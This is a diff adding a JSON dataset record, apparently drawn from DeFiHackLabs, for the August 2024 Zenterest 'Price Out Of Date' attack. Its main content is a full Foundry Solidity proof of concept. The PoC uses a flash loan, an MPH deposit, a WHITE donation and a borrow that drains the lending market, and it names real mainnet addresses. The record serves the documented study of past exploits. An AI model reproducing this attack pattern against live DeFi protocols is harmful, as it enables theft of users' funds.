@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240816_zenterest",
+  "slug": "zenterest_priceoutofdate",
+  "vuln_type": "Price Out Of Date",
+  "protocol_name": "Zenterest",
+  "attack_date": "2024-08-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Zenterest - Price Out Of Date - Lost: ~21000 USD - Lost: ~21000 USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// TX : https://etherscan.io/tx/0xfe8bc757d87e97a5471378c90d390df47e1b29bb9fca918b94acd8ecfaadc598\n// Profit : ~ 21000 USD\n// REASON : Price Out Of Date\n\ncontract ContractTest is Test {\n    address attacker = address(this);\n    Uni_Pair_V3 Pool = Uni_Pair_V3(0xC5c134A1f112efA96003f8559Dba6fAC0BA77692);\n    IERC20 WHITE = IERC20(0x5F0E628B693018f639D10e4A4F59BD4d8B2B6B44);\n    IERC20 MPH = IERC20(0x8888801aF4d980682e47f1A9036e589479e835C5);\n    IUnitroller unitroller = IUnitroller(0x606246e9EF6C70DCb6CEE42136cd06D127E2B7C7);\n    ICErc20Delegate zenWHITE = ICErc20Delegate(0xE3334e66634acF17B2b97ab560ec92D6861b25fa);\n    ICErc20Delegate zenMPH = ICErc20Delegate(0x4dD6D5D861EDcD361455b330fa28c4C9817dA687);\n\n    function setUp() external {\n        vm.createSelectFork(\"mainnet\", 20_541_640 - 1);\n        vm.label(address(WHITE), \"WHITE\");\n        vm.label(address(MPH), \"MPH\");\n        vm.label(address(Pool), \"Pool\");\n        vm.label(address(unitroller), \"unitroller\");\n        vm.label(address(zenWHITE), \"zenWHITE\");\n        vm.label(address(zenMPH), \"zenMPH\");\n    }\n\n    function testExploit() external {\n        vm.prank(0x90744C976F69c7d112E8Fe85c750ACe2a2c16f15);\n        MPH.transfer(attacker, 23_200 ether);\n        Pool.flash(attacker, 85 ether, 0, \"\");\n    }\n\n    function uniswapV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) external {\n        address[] memory cTokens = new address[](1);\n        cTokens[0] = address(zenMPH);\n        unitroller.enterMarkets(cTokens);\n        MPH.approve(address(zenMPH), type(uint256).max);\n        MPH.transfer(address(zenMPH), 2000 ether);\n        zenMPH.mint(21_200 ether);\n\n        uint256 WHITEBal = WHITE.balanceOf(attacker);\n        WHITE.transfer(address(zenWHITE), WHITEBal);\n        zenWHITE.accrueInterest();\n\n        uint256 borrowAmount = WHITE.balanceOf(address(zenWHITE));\n        zenWHITE.borrow(borrowAmount);\n\n        WHITE.transfer(address(Pool), WHITEBal + fee0);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-08/Zenterest_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~21000 USD"
+  }
+}
